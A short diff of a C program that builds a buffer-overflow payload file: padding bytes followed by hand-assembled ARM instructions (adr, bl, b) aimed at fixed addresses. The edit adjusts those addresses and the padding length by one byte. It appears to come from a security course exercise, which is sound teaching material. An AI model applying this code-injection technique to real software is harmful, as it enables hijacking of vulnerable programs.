@@ -26,16 +26,16 @@ int main() {
         fputc(0x41, psFile);
     }
     
-    adrCode = MiniAssembler_adr(0, 0x420065, 0x420076);
+    adrCode = MiniAssembler_adr(0, 0x420065, 0x420077);
     fwrite(&adrCode, sizeof(unsigned int), 1, psFile);
 
-    branchlinkCode = MiniAssembler_bl(0x400670, 0x42007a);
+    branchlinkCode = MiniAssembler_bl(0x400670, 0x42007b);
     fwrite(&branchlinkCode, sizeof(unsigned int), 1, psFile);
 
-    branchCode = MiniAssembler_b(0x4008b0, 0x42007e);
+    branchCode = MiniAssembler_b(0x4008b0, 0x42007f);
     fwrite(&branchCode, sizeof(unsigned int), 1, psFile);
 
-    for (buffer = 42; buffer < 48; buffer++) {
+    for (buffer = 43; buffer < 48; buffer++) {
         fputc('A', psFile);
     }
 
